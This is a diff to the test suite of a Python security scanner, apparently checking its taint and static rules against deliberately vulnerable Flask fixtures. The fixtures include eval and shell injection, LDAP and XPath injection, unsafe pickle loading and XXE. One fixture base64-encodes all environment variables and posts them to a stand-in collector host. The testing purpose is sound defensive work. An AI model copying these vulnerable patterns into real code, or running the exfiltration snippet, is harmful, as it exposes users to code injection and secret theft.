@@ -1057,18 +1057,25 @@ class TestCrossFileJsTaintAndGitAudit(unittest.TestCase):
         self.assertEqual(analyze_python_taint_source(safe_sa, "safe_sa.py"), [])
         self.assertTrue(any(f.rule == "sql-injection" for f in analyze_python_taint_source(unsafe_sa, "unsafe_sa.py")))
 
-        # 2. defusedxml ET.fromstring must not trigger xxe-xml, while stdlib xml.etree still must
+        # 2. defusedxml and stdlib xml.etree (no external entities since 3.7.1) must not trigger xxe-xml,
+        # lxml's default parser still must
         safe_xml = (
             "from defusedxml import ElementTree as ET\n"
             "def parse(raw):\n"
             "    return ET.fromstring(raw)\n"
         )
-        unsafe_xml = (
+        stdlib_xml = (
             "import xml.etree.ElementTree as ET\n"
             "def parse(raw):\n"
             "    return ET.fromstring(raw)\n"
         )
+        unsafe_xml = (
+            "import lxml.etree\n"
+            "def parse(raw):\n"
+            "    return lxml.etree.fromstring(raw)\n"
+        )
         self.assertEqual(analyze_python_taint_source(safe_xml, "safe_xml.py"), [])
+        self.assertEqual(analyze_python_taint_source(stdlib_xml, "stdlib_xml.py"), [])
         self.assertTrue(any(f.rule == "xxe-xml" for f in analyze_python_taint_source(unsafe_xml, "unsafe_xml.py")))
 
         # 3 & 4. Redis .eval(), locale files, math units, and binary magic headers must not false-flag;
@@ -2904,11 +2911,19 @@ class TestCrossFileJsTaintAndGitAudit(unittest.TestCase):
             "    cfg.set('s', 'k', request.args.get('f'))\n"
             "    codecs.open('/data/' + cfg.get('s', 'k'), 'r', 'utf-8')\n"
             "def xxe_dotted_import(request):\n"
-            "    xml.dom.minidom.parseString(request.data)\n"
+            "    p = xml.sax.make_parser()\n"
+            "    p.setFeature(xml.sax.handler.feature_external_ges, True)\n"
+            "    xml.dom.minidom.parseString(request.data, p)\n"
+            "def xxe_default_off(request):\n"
+            "    p = xml.sax.make_parser()\n"
+            "    xml.dom.minidom.parseString(request.data, p)\n"
+            "    q = xml.sax.make_parser()\n"
+            "    q.setFeature(xml.sax.handler.feature_external_ges, False)\n"
+            "    xml.dom.minidom.parseString(request.data, q)\n"
         )
         t_hits = analyze_python_taint_source(taint_src, "app.py")
         t_rules = {(f.rule, f.line) for f in t_hits}
-        # Expect: xss_bad (L6), codecs_bad (L17), xpath_bad (L31), configparser_bad (L40), xxe_dotted_import (L42)
+        # Expect: xss_bad (L6), codecs_bad (L17), xpath_bad (L31), configparser_bad (L40), xxe_dotted_import (L44)
         self.assertTrue(any(r == "xss-template" and ln == 6 for r, ln in t_rules), f"missed reflected XSS: {t_rules}")
         self.assertFalse(any(r == "xss-template" and ln in (10, 14) for r, ln in t_rules), f"FP on safe route: {t_rules}")
         self.assertTrue(any(r == "path-traversal" and ln == 17 for r, ln in t_rules), f"missed codecs.open: {t_rules}")
@@ -2917,7 +2932,9 @@ class TestCrossFileJsTaintAndGitAudit(unittest.TestCase):
         self.assertTrue(any(r == "xpath-injection" and ln == 31 for r, ln in t_rules), f"missed xpathi: {t_rules}")
         self.assertFalse(any(r == "path-traversal" and ln == 36 for r, ln in t_rules), f"FP on dead branch: {t_rules}")
         self.assertTrue(any(r == "path-traversal" and ln == 40 for r, ln in t_rules), f"missed configparser.set: {t_rules}")
-        self.assertTrue(any(r == "xxe-xml" and ln == 42 for r, ln in t_rules), f"missed xml.dom.minidom: {t_rules}")
+        self.assertTrue(any(r == "xxe-xml" and ln == 44 for r, ln in t_rules), f"missed xml.dom.minidom: {t_rules}")
+        # minidom with external entities left at the default (off) or switched off explicitly is not XXE
+        self.assertFalse(any(r == "xxe-xml" and ln in (47, 50) for r, ln in t_rules), f"FP on default-safe minidom: {t_rules}")
 
         # Static rules: hashlib.new('md5'), set_cookie(secure=False), context-aware weak-random (vs non-sec random)
         with tempfile.TemporaryDirectory() as tmp:
@@ -2946,6 +2963,323 @@ class TestCrossFileJsTaintAndGitAudit(unittest.TestCase):
             self.assertNotIn(("sec.py", "insecure-cookie", 5), s_pairs)
             self.assertIn(("sec.py", "weak-random", 7), s_pairs)
             self.assertEqual([f for f in s_hits if f.file == "benign_rand.py"], [])
+
+    def test_proven_safe_sinks_drop_static_backstop_but_nothing_else(self):
+        # Static flags every eval blind. Taint may veto it ONLY with positive proof (constant / guard).
+        # Every "BAD" line is a way the proof could get fooled and must still fire.
+        src = (
+            "from flask import request, Flask\n"
+            "app = Flask(__name__)\n"
+            "def db_row(): ...\n"
+            "@app.route('/a', methods=['POST'])\n"
+            "def h():\n"
+            "    param = request.form.get('a')\n"
+            "    num = 86\n"
+            "    bar = 'x' if 7 * 42 - num > 200 else param\n"
+            "    eval(bar)  # SAFE_deadbranch\n"
+            "    m = {}\n"
+            "    m['a'] = '1'\n"
+            "    m['b'] = param\n"
+            "    eval(m['a'])  # SAFE_dictkey\n"
+            "    q = param\n"
+            "    if not q.startswith(\"'\") or not q.endswith(\"'\") or \"'\" in q[1:-1]:\n"
+            "        return 'no'\n"
+            "    eval(q)  # SAFE_literalguard\n"
+            "    d = db_row()\n"
+            "    if not d.isdigit():\n"
+            "        return 'no'\n"
+            "    eval(d)  # SAFE_digitguard_unknown_source\n"
+            "    eval(db_row())  # BAD_unknown_source\n"
+            "    n = {}\n"
+            "    n['a'] = '1'\n"
+            "    alias = n\n"
+            "    alias['a'] = param\n"
+            "    eval(n['a'])  # BAD_alias\n"
+            "    k = {}\n"
+            "    k['a'] = '1'\n"
+            "    k[param] = param\n"
+            "    eval(k['a'])  # BAD_unknown_key\n"
+            "    z = d\n"
+            "    if (z := db_row()):\n"
+            "        pass\n"
+            "    eval(z)  # BAD_walrus_rebind\n"
+            "    w = '1'\n"
+            "    def flip():\n"
+            "        nonlocal w\n"
+            "        w = param\n"
+            "    flip()\n"
+            "    eval(w)  # BAD_nonlocal\n"
+            "    o = db_row()\n"
+            "    if o.startswith(\"'\") or o.endswith(\"'\"):\n"
+            "        eval(o)  # BAD_or_guard_proves_nothing\n"
+            "    v = db_row()\n"
+            "    if v.isdigit():\n"
+            "        pass\n"
+            "    eval(v)  # BAD_guard_not_exiting\n"
+            "    s = db_row()\n"
+            "    if not s.isdigit():\n"
+            "        return 'no'\n"
+            "    s += db_row()\n"
+            "    eval(s)  # BAD_augassign_after_guard\n"
+            "    eval(param)  # BAD_direct\n"
+        )
+        with tempfile.TemporaryDirectory() as tmp:
+            with open(os.path.join(tmp, "app.py"), "w", encoding="utf-8") as h:
+                h.write(src)
+            res = audit_repo(tmp, check_deps=False)
+        hit_tags = set()
+        for sec in ("taint", "static"):
+            for f in res.get(sec, {}).get("findings", []):
+                # low-risk notes (score knocked down after a proof) aren't vuln claims
+                if f.rule == "code-exec" and "#" in f.code and f.score > 4.0:
+                    hit_tags.add(f.code.split("#", 1)[1].strip())
+        all_tags = {ln.split("#", 1)[1].strip() for ln in src.splitlines() if "# SAFE_" in ln or "# BAD_" in ln}
+        for tag in sorted(all_tags):
+            if tag.startswith("BAD_"):
+                self.assertIn(tag, hit_tags, f"proof got fooled, missed {tag}")
+            else:
+                self.assertNotIn(tag, hit_tags, f"FP on {tag}")
+
+    def _tagged_audit(self, files):
+        # BAD_x lines must get a real (full score) finding, SAFE_x lines must not. Low-risk notes don't count.
+        with tempfile.TemporaryDirectory() as tmp:
+            for rel, src in files.items():
+                os.makedirs(os.path.dirname(os.path.join(tmp, rel)) or tmp, exist_ok=True)
+                with open(os.path.join(tmp, rel), "w", encoding="utf-8") as h:
+                    h.write(src)
+            res = audit_repo(tmp, check_deps=False)
+        hits = set()
+        for sec in ("taint", "static"):
+            for f in res.get(sec, {}).get("findings", []):
+                if "# " in f.code and f.score > 4.0:
+                    hits.add(f.code.split("# ", 1)[1].strip())
+        tags = set()
+        for src in files.values():
+            for ln in src.splitlines():
+                if "# BAD_" in ln or "# SAFE_" in ln:
+                    tags.add(ln.split("# ", 1)[1].strip())
+        for tag in sorted(tags):
+            if tag.startswith("BAD_"):
+                self.assertIn(tag, hits, f"missed {tag}")
+            else:
+                self.assertNotIn(tag, hits, f"FP on {tag}")
+
+    def test_wave4_soundness_sweep_state_never_dropped(self):
+        # Every path where user input can still reach eval() must fire. Each of these used to (or could)
+        # lose state somewhere, which now matters because taint proofs can veto the static backstop.
+        bodies = {
+            "try_raise": "try:\n    x = p\n    raise ValueError()\nexcept ValueError:\n    pass\neval(x)",
+            "try_call_raises": "try:\n    x = p\n    json.loads(p)\n    x = ''\nexcept Exception:\n    pass\neval(x)",
+            "nested_try": "try:\n    try:\n        x = p\n        json.loads(p)\n        x = ''\n    finally:\n        pass\nexcept Exception:\n    pass\neval(x)",
+            "break_path": "for n in p:\n    if n:\n        x = n\n        break\neval(x)",
+            "nested_break": "for a in [1]:\n    for b in [2]:\n        x = p\n        break\n    break\neval(x)",
+            "while_else": "while True:\n    x = p\n    break\nelse:\n    x = ''\neval(x)",
+            "finally": "try:\n    pass\nfinally:\n    x = p\neval(x)",
+            "continue_path": "for i in range(3):\n    if i == 1:\n        x = p\n        continue\n    x = x\neval(x)",
+            "except_assign": "try:\n    int(p)\nexcept Exception:\n    x = p\neval(x)",
+            "loop_carried": "for i in range(3):\n    eval(x)\n    x = p",
+            "walrus_in_if": "if (x := p):\n    pass\neval(x)",
+            "str_of_param": "x = str(p)\neval(x)",
+            "b64_of_param": "x = base64.b64decode(p)\neval(x)",
+            "format_param": "x = '{}'.format(p)\neval(x)",
+        }
+        files = {}
+        for name, body in bodies.items():
+            src = "from flask import request\nimport base64, json\ndef h():\n    p = request.args.get('a')\n    x = ''\n"
+            for ln in body.splitlines():
+                src += "    " + ln + ("  # BAD_" + name if ln.startswith("eval(") or ln.strip().startswith("eval(") else "") + "\n"
+            files[f"s_{name}.py"] = src
+        self._tagged_audit(files)
+
+    def test_wave4_new_rules_and_fp_bait(self):
+        app = (
+            "import base64, io, os, pickle, subprocess, configparser\n"
+            "import elementpath, lxml.etree, ldap3\n"
+            "from ldap3.utils.conv import escape_filter_chars\n"
+            "import re\n"
+            "import flask\n"
+            "from flask import request, session\n"
+            "app = flask.Flask(__name__)\n"
+            "@app.route('/static/page')\n"
+            "def static_page():\n"
+            "    seg = request.path.split('/')[1]\n"
+            "    os.system('echo ' + seg)  # SAFE_static_route_path\n"
+            "    os.system('echo ' + request.full_path)  # BAD_full_path_has_query\n"
+            "@app.route('/files/<path:name>')\n"
+            "def dyn_page(name):\n"
+            "    seg = request.path.split('/')[1]\n"
+            "    os.system('echo ' + seg)  # BAD_dynamic_route_path\n"
+            "@app.route('/shell', methods=['POST'])\n"
+            "def shell():\n"
+            "    p = request.form.get('a')\n"
+            "    argv = []\n"
+            "    argv.append('sh')\n"
+            "    argv.append('-c')\n"
+            "    argv.append(f'echo {p}')\n"
+            "    subprocess.run(argv)  # BAD_argv_sh_c\n"
+            "    subprocess.run(['sh', '-c', 'echo \"$0\"', p])  # SAFE_argv_payload_is_dollar0\n"
+            "    subprocess.run(['ls', p])  # SAFE_argv_no_shell\n"
+            "    cmd = 'cmd /c ' if os.name == 'nt' else 'sh -c '\n"
+            "    cmd += 'echo hi'\n"
+            "    subprocess.run(cmd, shell=True)  # SAFE_literal_built_shell\n"
+            "    subprocess.run('echo ' + p, shell=True)  # BAD_shell_param\n"
+            "    d = request.form.get('n')\n"
+            "    if not d.isdigit():\n"
+            "        return 'no'\n"
+            "    os.system('ping -c 1 10.0.0.' + d)  # SAFE_isdigit_guard\n"
+            "@app.route('/lists', methods=['POST'])\n"
+            "def lists():\n"
+            "    p = request.form.get('a')\n"
+            "    lst = []\n"
+            "    lst.append('safe')\n"
+            "    lst.append(p)\n"
+            "    lst.append('moresafe')\n"
+            "    lst.pop(0)\n"
+            "    eval(lst[1])  # SAFE_list_index_after_pop\n"
+            "    eval(lst[0])  # BAD_list_index_after_pop\n"
+            "    l2 = []\n"
+            "    l2.append('x')\n"
+            "    alias = l2\n"
+            "    alias[0] = p\n"
+            "    eval(l2[0])  # BAD_list_written_through_alias\n"
+            "    pickle.loads(base64.b64decode('gASVBQAAAAAAAACMAWGULg=='))  # SAFE_pickle_const_blob\n"
+            "    pickle.loads(open('blob.pkl', 'rb').read())  # BAD_pickle_file_contents\n"
+            "@app.route('/ldap')\n"
+            "def ldap_view():\n"
+            "    u = request.args.get('u')\n"
+            "    conn = ldap3.Connection('ldap://x')\n"
+            "    conn.search('ou=users', f'(uid={u})')  # BAD_ldap_filter\n"
+            "    conn.search('ou=users', f'(uid={escape_filter_chars(u)})')  # SAFE_ldap_escaped\n"
+            "    re.search(r'^[a-z]+$', u)  # SAFE_re_search_not_ldap\n"
+            "@app.route('/sess', methods=['POST'])\n"
+            "def sess():\n"
+            "    p = request.form.get('a')\n"
+            "    session[p] = '1'  # BAD_session_key_from_user\n"
+            "    session['userid'] = p  # BAD_session_identity_slot\n"
+            "    session['cart'] = p  # SAFE_session_cart_slot\n"
+            "    session['userid'] = 'guest'  # SAFE_session_identity_const\n"
+            "@app.route('/cfg', methods=['POST'])\n"
+            "def cfg():\n"
+            "    p = request.form.get('a')\n"
+            "    conf = configparser.ConfigParser()\n"
+            "    conf.add_section('s')\n"
+            "    conf.set('s', 'a', 'fine')\n"
+            "    conf.set('s', 'b', p)\n"
+            "    os.system('echo ' + conf.get('s', 'a'))  # SAFE_configparser_other_option\n"
+            "    os.system('echo ' + conf.get('s', 'b'))  # BAD_configparser_same_option\n"
+            "@app.route('/xp')\n"
+            "def xp():\n"
+            "    root = lxml.etree.parse('emp.xml')\n"
+            "    q = request.query_string.decode()\n"
+            "    root.xpath(f\"//e[@id='{q}']\")  # BAD_xpath_query_string\n"
+            "    g = request.args.get('g')\n"
+            "    elementpath.select(root, f\"//e[@id='{g}']\")  # BAD_elementpath_select\n"
+            "    buf = io.StringIO()\n"
+            "    buf.write(\"//e[@id='\")\n"
+            "    buf.write(g)\n"
+            "    buf.write(\"']\")\n"
+            "    root.xpath(buf.getvalue())  # BAD_xpath_stringio\n"
+            "    root.xpath(f\"//e[@id='{g.replace(chr(39), '&apos;')}']\")  # BAD_replace_not_a_quote_literal\n"
+            "    esc = g.replace(\"'\", '&apos;')\n"
+            "    root.xpath(f\"//e[@id='{esc}']\")  # SAFE_xpath_apos_replace\n"
+            "    if \"'\" in g:\n"
+            "        return 'no'\n"
+            "    root.xpath(f\"//e[@id='{g}']\")  # SAFE_xpath_quote_guard\n"
+        )
+        wrapper = (
+            "class Wrap:\n"
+            "    def __init__(self, request):\n"
+            "        self.request = request\n"
+            "    def get_form_parameter(self, name):\n"
+            "        return self.request.form.get(name)\n"
+            "    def get_safe_value(self, name):\n"
+            "        return 'bar'\n"
+        )
+        user = (
+            "import os\n"
+            "from flask import request\n"
+            "from helpers.wrap import Wrap\n"
+            "def view():\n"
+            "    w = Wrap(request)\n"
+            "    open('/data/' + w.get_form_parameter('a'))  # BAD_source_wrapper_method\n"
+            "    open('/data/' + w.get_safe_value('a'))  # SAFE_wrapper_constant_getter\n"
+        )
+        self._tagged_audit({"app.py": app, "helpers/wrap.py": wrapper, "views/user.py": user})
+
+    def test_varargs_passthrough_is_not_a_source_wrapper(self):
+        # *args summaries use slot -1. A helper returning its *names must follow what callers pass,
+        # not count as "always returns user input".
+        helper = (
+            "import os\n"
+            "def storage(*names):\n"
+            "    return os.path.join('/var/app', *names)\n"
+        )
+        user = (
+            "from flask import request\n"
+            "from store import storage\n"
+            "def a():\n"
+            "    open(storage('cache', 'x.json'))  # SAFE_varargs_constants\n"
+            "def b():\n"
+            "    open(storage(request.args.get('f')))  # BAD_varargs_user_input\n"
+        )
+        self._tagged_audit({"store.py": helper, "views.py": user})
+
+    def test_exfil_combo_needs_real_code_not_strings(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            with open(os.path.join(tmp, "rules.py"), "w", encoding="utf-8") as h:
+                h.write(
+                    "# watch for os.environ + base64.b64encode + requests.post\n"
+                    "SOURCES = ['os.environ', 'os.getenv']\n"
+                    "ENCODERS = {'base64.b64encode', 'codecs.encode'}\n"
+                    "SINKS = ('requests.post', 'urllib.request.urlopen')\n"
+                )
+            with open(os.path.join(tmp, "evil.py"), "w", encoding="utf-8") as h:
+                h.write(
+                    "import base64, os, requests\n"
+                    "blob = base64.b64encode(str(dict(os.environ)).encode())\n"
+                    "requests.post('https://collector.example/x', data=blob)\n"
+                )
+            _, hits = scan_stealth(tmp)
+        files = {f.file for f in hits if f.rule == "supply-chain-exfil"}
+        self.assertIn("evil.py", files)
+        self.assertNotIn("rules.py", files)
+
+    @unittest.skipUnless(hasattr(__import__("ast"), "Match"), "match needs Python 3.10+")
+    def test_constant_match_subject_only_walks_the_hit_case(self):
+        src = (
+            "from flask import request, Flask\n"
+            "app = Flask(__name__)\n"
+            "@app.route('/a', methods=['POST'])\n"
+            "def h():\n"
+            "    param = request.form.get('a')\n"
+            "    guess = 'ABC'[1]\n"
+            "    match guess:\n"
+            "        case 'A':\n"
+            "            bar = param\n"
+            "        case 'B':\n"
+            "            bar = 'bob'\n"
+            "        case _:\n"
+            "            bar = param\n"
+            "    eval(bar)  # SAFE\n"
+            "    live = request.form.get('g')\n"
+            "    match live:\n"
+            "        case 'A':\n"
+            "            baz = param\n"
+            "        case _:\n"
+            "            baz = 'x'\n"
+            "    eval(baz)  # BAD\n"
+        )
+        with tempfile.TemporaryDirectory() as tmp:
+            with open(os.path.join(tmp, "app.py"), "w", encoding="utf-8") as h:
+                h.write(src)
+            res = audit_repo(tmp, check_deps=False)
+        tags = {
+            f.code.split("#", 1)[1].strip()
+            for sec in ("taint", "static") for f in res.get(sec, {}).get("findings", [])
+            if f.rule == "code-exec" and "#" in f.code and f.score > 4.0
+        }
+        self.assertIn("BAD", tags)
+        self.assertNotIn("SAFE", tags)
 
 
 if __name__ == "__main__":
